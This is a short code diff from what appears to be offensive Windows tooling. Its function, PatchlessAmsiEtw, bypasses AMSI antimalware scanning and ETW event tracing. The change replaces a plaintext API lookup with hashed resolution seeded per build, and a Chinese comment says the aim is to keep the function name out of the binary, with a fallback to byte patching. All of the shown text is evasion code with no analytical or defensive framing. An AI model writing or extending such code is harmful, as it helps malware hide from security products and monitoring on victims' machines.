@@ -160,7 +160,9 @@ BOOL PatchlessAmsiEtw(void)
 	if (!hNtdll || !ResolveThreadApis())
 		return FALSE;
 
-	pRtlAddVEH = (pfnRtlAddVectoredExceptionHandler)ApiWin->GetProcAddress(hNtdll, "RtlAddVectoredExceptionHandler");
+	/* 按哈希取（哈希宏跟随每构建种子），二进制里不留 "RtlAddVectoredExceptionHandler" 明文。
+	   取不到就返回 FALSE，调用方自动回落到字节补丁路径（不会因此起不来）。 */
+	pRtlAddVEH = (pfnRtlAddVectoredExceptionHandler)GetSymbolAddress(hNtdll, HASH_FUNC_RTLADDVECTOREDEXCEPTIONHANDLER);
 	if (!pRtlAddVEH)
 		return FALSE;
 
